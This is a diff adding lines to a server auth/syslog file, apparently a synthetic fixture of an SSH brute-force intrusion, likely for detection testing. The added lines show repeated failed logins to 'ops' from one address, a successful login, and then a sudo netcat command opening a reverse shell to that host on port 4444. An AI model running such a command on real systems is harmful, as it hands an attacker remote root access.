@@ -56,3 +56,18 @@ Dec 15 04:00:28 app02 kernel: [9014.689497] [UFW BLOCK] IN=eth0 OUT= MAC=52:54:0
 Dec 15 04:00:30 app02 kernel: [9015.783057] [UFW BLOCK] IN=eth0 OUT= MAC=52:54:00:12:34:56 SRC=203.0.113.57 DST=198.51.100.10 LEN=44 TTL=52 ID=40358 PROTO=TCP SPT=52265 DPT=9200 WINDOW=1024 RES=0x00 SYN URGP=0
 Dec 15 07:50:00 app02 sshd[2322]: Accepted publickey for backup from 10.0.0.6 port 37479 ssh2
 Dec 15 07:52:00 app02 sudo:   backup : TTY=pts/0 ; PWD=/home/backup ; USER=root ; COMMAND=/usr/bin/rsync -a /etc /srv/backup
+Dec 19 03:00:00 db03 sshd[6486]: Failed password for ops from 203.0.113.89 port 33939 ssh2
+Dec 19 03:00:01 db03 sshd[7915]: Failed password for ops from 203.0.113.89 port 42164 ssh2
+Dec 19 03:00:02 db03 sshd[5862]: Failed password for ops from 203.0.113.89 port 54996 ssh2
+Dec 19 03:00:03 db03 sshd[6598]: Failed password for ops from 203.0.113.89 port 38344 ssh2
+Dec 19 03:00:04 db03 sshd[6623]: Failed password for ops from 203.0.113.89 port 43695 ssh2
+Dec 19 03:00:05 db03 sshd[8802]: Failed password for ops from 203.0.113.89 port 50752 ssh2
+Dec 19 03:00:06 db03 sshd[8311]: Failed password for ops from 203.0.113.89 port 51741 ssh2
+Dec 19 03:00:07 db03 sshd[5562]: Failed password for ops from 203.0.113.89 port 36410 ssh2
+Dec 19 03:00:08 db03 sshd[6747]: Failed password for ops from 203.0.113.89 port 54479 ssh2
+Dec 19 03:00:09 db03 sshd[2629]: Failed password for ops from 203.0.113.89 port 53741 ssh2
+Dec 19 03:00:10 db03 sshd[7712]: Failed password for ops from 203.0.113.89 port 51793 ssh2
+Dec 19 03:00:11 db03 sshd[3087]: Failed password for ops from 203.0.113.89 port 42337 ssh2
+Dec 19 03:00:12 db03 sshd[1919]: Accepted password for ops from 203.0.113.89 port 35079 ssh2
+Dec 19 03:05:00 db03 sshd[4848]: Accepted publickey for ops from 10.7.0.4 port 53930 ssh2
+Dec 19 03:06:00 db03 sudo:      ops : TTY=pts/0 ; PWD=/home/ops ; USER=root ; COMMAND=/usr/bin/nc 203.0.113.89 4444 -e /bin/bash
